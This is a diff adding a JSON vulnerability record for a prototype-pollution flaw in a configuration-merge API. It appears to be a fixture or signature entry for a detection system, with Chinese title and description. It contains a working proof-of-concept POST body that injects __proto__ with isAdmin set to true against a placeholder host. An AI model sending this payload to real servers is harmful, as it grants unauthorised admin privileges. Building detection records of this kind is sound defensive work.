@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0083",
+  "vuln_type": "prototype_pollution",
+  "cwe": "CWE-1321",
+  "title": "配置合并接口 __proto__ 原型污染",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "api.example.com", "port": 443},
+  "poc": {
+    "method": "POST",
+    "uri": "https://api.example.com/api/config/merge",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "Referer": "https://api.example.com/"
+    },
+    "query": {},
+    "body": "settings={\"__proto__\":{\"isAdmin\":true}}",
+    "client_ip": "203.0.113.139"
+  },
+  "description": "新增漏洞类型：不可信 JSON 对象参与深合并，__proto__ 键改写原型，参数值命中特征"
+}
